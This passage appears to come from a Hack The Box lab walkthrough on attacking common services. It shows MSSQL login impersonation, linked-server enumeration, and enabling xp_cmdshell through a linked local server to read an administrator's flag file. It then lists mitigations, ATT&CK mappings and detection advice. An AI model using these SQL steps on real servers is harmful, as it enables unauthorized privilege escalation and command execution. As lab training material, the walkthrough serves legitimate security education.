+Let’s use it and impersonate him:
+EXECUTE AS LOGIN = ‘john’;
+
+Now, going back the txt files extracted from the SMB server, one of them was
+this file: ‘imported_data/IT/John/information.txt’. let’s read its content:
+
+```
+1
+cat imported_data/IT/John/information.txt
+```
+
+The file’s content indicates the existence of a local linked server.
+Let’s investigate it in the mssql john user CLI:
+SELECT srvname, isremote FROM sysservers
+
+[img: Figure 40.1 — Lab execution and output verification (Page 40)]
+Figure 40.1 — Lab execution and output verification (Page 40)
+
+[img: Figure 40.2 — Lab execution and output verification (Page 40)]
+Figure 40.2 — Lab execution and output verification (Page 40)
+
+[img: Figure 40.3 — Lab execution and output verification (Page 40)]
+Figure 40.3 — Lab execution and output verification (Page 40)
+
+There are 2 servers, the value ‘0’ for ‘isremote’ indicates linked local server.
+that would be ‘LOCAL.TEST.LINKED.SRV’.
+
+We can use the linked local server to bypass the restriction on execute
+‘xp_cmdshell’ commands (which will not work normally, it will return no
+permission).
+We will run the sequence of mssql commands:
+EXECUTE(‘EXEC sp_configure ‘‘show advanced options’’, 1;
+RECONFIGURE;’) AT [LOCAL.TEST.LINKED.SRV];
+
+EXECUTE(‘EXEC sp_configure ‘‘xp_cmdshell’’, 1;
+RECONFIGURE;’) AT [LOCAL.TEST.LINKED.SRV];
+
+EXECUTE(‘xp_cmdshell ‘‘type
+C:\Users\Administrator\Desktop\flag.txt’’’) AT
+[LOCAL.TEST.LINKED.SRV];
+
+Those commands basically execute the
+
+Commands with the ‘xp_cmdshell’, but with the use of the local linked server in
+order to bypass the restrictions, and execute cmd commands (note, they will
+not work with fiona, as that user doesn’t has the permissions to do so. It has to
+be run with john user.
+The command will enable the ‘xp_cmdshell’, and then use the ‘xp_cmdshell’ to
+get the flag from the administrator’s flag:
+
+[img: Figure 41.1 — Lab execution and output verification (Page 41)]
+Figure 41.1 — Lab execution and output verification (Page 41)
+
+[img: Figure 41.2 — Lab execution and output verification (Page 41)]
+Figure 41.2 — Lab execution and output verification (Page 41)
+
+## Enterprise Defense & Mitigation Blueprint
+
+To neutralize the attack vectors demonstrated throughout this module, security engineers and infrastructure administrators should implement layered defense-in-depth controls:
+
+- Principle of Least Privilege (PoLP): Strictly segregate administrative rights, isolate service accounts into managed domains (gMSAs), and strip unnecessary capabilities (`CAP_SETUID`, `SeImpersonatePrivilege`).
+
+- Input Validation & Parameterization: Neutralize command injection, LFI, and parameter tampering at the source by utilizing strict type allowlists, parameterized ORMs, and secure input sanitization.
+
+- Network Boundary Segmentation: Isolate sensitive internal management ports (SSH, WinRM, SMB, RDP, SQL) behind bastion hosts and multi-factor VPN gateways with network-level microsegmentation.
+
+- Telemetry & Threat Detection: Forward audit logs (Sysmon, Windows Event Logs, Linux Auditd, Zeek) to a centralized SIEM with behavioral rules targeting anomalous process spawning (`cmd.exe` from `w3wp.exe`, unexpected SUID execution, or mass port probing).
+
+## MITRE ATT&CK Mapping & Threat Matrix
+
+| Security Domain | Mapping Specification |
+
+| Primary Tactic | Enterprise Penetration Testing & Adversary Simulation |
+
+| Mitre Techniques | T1021.002, T1078, T1110 |
+
+| Common Weakness Enumerations | CWE-287, CWE-200 |
+
+### Adversary Tradecraft & Technique Breakdown
+
+| Technique ID | Technique Name | Tactic | Applied Offensive / Defensive Context |
+
+| T1021.002 | Remote Services: SMB/Windows Admin Shares | Lateral Movement | Enumerating and writing payloads to accessible SMB shares |
+
+| T1078 | Valid Accounts | Initial Access / Persistence | Authenticating with default or leaked credentials against SSH, FTP, MSSQL |
+
+| T1110 | Brute Force | Credential Access | Automated dictionary attacks against database and remote access protocols |
+
+### Identified Common Weakness Enumerations (CWE)
+
+- [CWE-287 : Improper Authentication](https://cwe.mitre.org/data/definitions/287.html)
+
+- [CWE-200 : Information Exposure Through Misconfigured Service ACLs](https://cwe.mitre.org/data/definitions/200.html)
+
+## Detection Engineering & Defensive Countermeasures
+
+Modern enterprise security programs must implement proactive, layered defense-in-depth controls to detect and mitigate the techniques covered in this module:
+
+- Centralize and alert on unauthorized SMB administrative share queries (`C$`, `ADMIN$`, `IPC$`) from unmanaged endpoints.
+
+- Deploy network segmentation ensuring critical database ports (1433, 3306, 5432) and SSH (22) are non-routable from the public internet.
+
+- Enforce key-based authentication on SSH and disable root SSH login (`PermitRootLogin no`).
+
+## Authoritative References & Recommended Reading
+
+- [HTB Academy: Attacking Common Services](https://academy.hackthebox.com/module/116) — Official Hack The Box curriculum track
+
+- [HackTricks: Pentesting Services](https://book.hacktricks.wiki/en/network-services-pentesting/index.html) — Complete protocol enumeration and attack cheat sheet
+
+- [Impacket Network Protocols Toolkit](https://github.com/fortra/impacket) — Standard Python library for network protocol manipulation
+
+- [Nmap NSE Script Reference](https://nmap.org/nsedoc/) — Official NSE scripts for service probing
+
+ Fast Lab Solutions & Flags Summary Cheatsheet Component 
+
+Exercise Summary
+
+### Questions & Targets Summary
+
+        Quick reference table of questions, target commands, and checkpoints covered in this module.
+      
+
+0 Questions
+
+| Page / # | Lab Question | Flag / Answer | Walkthrough |
+
+ Bottom Series Next/Previous Controls 
+
+← Previous in series HTB Labs: Part 9 - File Inclusion - Full Solutions
+Next in series → HTB Labs: Part 11 - Attacking Common Applications - Full Solutions
